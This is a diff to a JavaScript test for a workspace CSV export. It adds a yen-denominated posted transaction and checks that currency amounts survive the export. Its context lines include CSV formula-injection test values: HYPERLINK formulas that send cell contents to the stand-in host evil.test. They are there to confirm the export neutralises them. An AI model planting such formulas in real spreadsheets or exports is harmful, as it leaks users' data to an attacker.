@@ -27,6 +27,9 @@ describe('#962 workspace CSV export', { skip: !hasDb && 'needs LF_TEST_DATABASE_
     await tx('usd', { description: ' =HYPERLINK("https://evil.test/x?d="&A1,"Open")', totalAmountCents: 1650000, currency: 'USD', reference: 'INV-1' });
     await tx('jpy', { description: 'Tokyo rent', totalAmountCents: 1000000, currency: 'JPY', reference: 'INV-2' });
     await tx('kwd', { description: 'Kuwait retainer', totalAmountCents: 12345, currency: 'KWD', reference: 'INV-3' });
+    // as the posting code stores a foreign entry: its lines in yen, its total in the books' dollars
+    await db.collection('transactions').doc(`${wsId}_posted`).set({ id: `${wsId}_posted`, workspaceId: wsId, date: '2026-11-18', type: 'actual', status: 'posted', description: 'Osaka hotel', currency: 'JPY', exchangeRate: 0.0065, totalAmountCents: 13000,
+      lines: [{ accountId: 'cash', amountCents: 20000 }, { accountId: 'sales', amountCents: -20000 }] });
     // J-10 (Agent #11): a formula-looking name/reference is text as well
     await tx('ref', { description: 'Ordinary sale', totalAmountCents: 500, currency: 'USD', reference: '=HYPERLINK("https://evil.test/collect")' });
     const app = await createApp();
@@ -60,5 +63,8 @@ describe('#962 workspace CSV export', { skip: !hasDb && 'needs LF_TEST_DATABASE_
     const yen = parsed.find(r => r[2] === 'Tokyo rent');
     assert.ok(yen, 'the yen row is in the parsed CSV');
     assert.equal(yen[1], '1000000', 'JPY 1000000 minor units round-trip unchanged (0 decimals, no /100)');
+    const posted = parsed.find(r => r[2] === 'Osaka hotel');
+    assert.deepEqual([posted?.[1], posted?.[7]], ['20000', 'JPY'], 'the yen of its lines, not the dollar total read as yen');
+    assert.equal(parsed[0][7], 'Currency');
   });
 });
